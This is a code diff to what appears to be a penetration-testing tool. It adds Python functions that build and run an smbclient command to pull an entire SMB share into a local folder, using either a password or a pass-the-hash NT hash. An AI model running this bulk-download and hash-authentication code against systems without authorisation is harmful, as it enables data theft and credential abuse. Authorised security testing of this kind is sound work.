@@ -396,6 +396,51 @@ def enum_authed(engagement, runner: Runner, host: str, user: str, secret: str,
     return result
 
 
+def find_smbclient() -> str | None:
+    return shutil.which("smbclient")
+
+
+def build_smbclient_cmd(host: str, share: str, user: str, secret: str,
+                        is_hash: bool, domain: str = "") -> list[str]:
+    """
+    Build the smbclient command that recursively pulls a whole share.
+    'prompt OFF; recurse ON; mget *' downloads the full tree into the cwd.
+    """
+    args = ["smbclient", f"//{host}/{share}"]
+    if domain:
+        args += ["-W", domain]
+    if is_hash:
+        nt = secret.split(":")[-1]          # accept LM:NT or a bare NT hash
+        args += ["-U", f"{user}%{nt}", "--pw-nt-hash"]
+    else:
+        args += ["-U", f"{user}%{secret}"]
+    args += ["-c", "prompt OFF; recurse ON; mget *"]
+    return args
+
+
+def smb_dump(host: str, share: str, user: str, secret: str, is_hash: bool,
+             domain: str, dest, timeout: int = 300) -> dict:
+    """
+    Recursively download `share` into `dest` with smbclient (mget).
+    Returns a small result dict; never raises.
+    """
+    if find_smbclient() is None:
+        return {"ok": False, "error": "smbclient not found in PATH (install it)",
+                "cmd": [], "output": ""}
+    dest.mkdir(parents=True, exist_ok=True)
+    cmd = build_smbclient_cmd(host, share, user, secret, is_hash, domain)
+    try:
+        proc = subprocess.run(cmd, capture_output=True, text=True,
+                              timeout=timeout, cwd=str(dest))
+        out = _strip_ansi((proc.stdout or "") + (proc.stderr or ""))
+        return {"ok": proc.returncode == 0, "error": None,
+                "cmd": cmd, "output": out, "returncode": proc.returncode}
+    except subprocess.TimeoutExpired:
+        return {"ok": False, "error": f"timeout after {timeout}s", "cmd": cmd, "output": ""}
+    except Exception as exc:  # noqa: BLE001
+        return {"ok": False, "error": str(exc), "cmd": cmd, "output": ""}
+
+
 def _absorb(engagement, host: str, step: str, output: str, summary: dict):
     """Store into the engagement whatever a given step produced."""
     if step == "shares":
